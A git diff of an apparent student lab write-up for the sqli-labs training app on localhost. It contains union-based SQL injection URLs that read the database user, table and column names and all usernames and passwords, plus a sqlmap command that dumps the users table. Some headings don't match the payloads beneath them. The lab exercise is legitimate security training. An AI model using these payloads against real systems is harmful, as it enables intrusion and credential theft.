@@ -71,17 +71,29 @@ php -S 127.0.0.1:8090 -t .
 ```
 ### Deliverable 3. A Union select that displays your own value for login name and password
 ```
-127.0.0.1:8090/sqli-labs-php7/Less-1/?id=-1' union select 1,user(),database()%20--+
+127.0.0.1:8090/Less-1/?id=-1' union select 1,user(),database()%20--+
 ```
 ### Deliverable 4. Another union that displays the mysql user and database
 ```
-127.0.0.1:8090/sqli-labs-php7/Less-1/?id=-1' union select 1,group_concat(table_name),3 from information_schema.tables where table_schema=database()--+
+127.0.0.1:8090/Less-1/?id=-1' union select 1,group_concat(table_name),3 from information_schema.tables where table_schema=database()--+
 ```
 Deliverable 5. A union that dumps all the tables in the current database
 ```
-127.0.0.1:8090/sqli-labs-php7/Less-1/?id=-1' union select 1,group_concat(column_name),3 from information_schema.columns where table_schema=database()--+
+127.0.0.1:8090/Less-1/?id=-1' union select 1,group_concat(column_name),3 from information_schema.columns where table_schema=database()--+
 ```
 Deliverable 6. A union that dumps all the usernames and passwords
 ```
-127.0.0.1:8090/sqli-labs-php7/Less-1/?id=-1' union select 1,group_concat(username),group_concat(password) from users --+
+127.0.0.1:8090/Less-1/?id=-1' union select 1,group_concat(username),group_concat(password) from users --+
 ```
+### Deliverable 7.  Figure out how to run sqlmap against the vulnerable uri:  http://127.0.0.1:8090/Less-1?id=1
+* Run this using Medium Difficulty and Intermediate Enumeration.
+* Figure out how to dump the contents of the users table in the security database.
+* Provide a screenshot showing the results of dumping the user's table.
+```
+sqlmap -u http://127.0.0.1:8090/Less-1/?id=1 -T users --level 2 --risk 2 --dump
+```
+I just said yes to all the prompts
+
+![image](https://user-images.githubusercontent.com/90120192/201976885-e942777d-c40e-4ab6-ba55-2baeed0b56a9.png)
+
+![image](https://user-images.githubusercontent.com/90120192/201976954-a75b4635-ba38-46aa-8ef0-6ae710d09648.png)
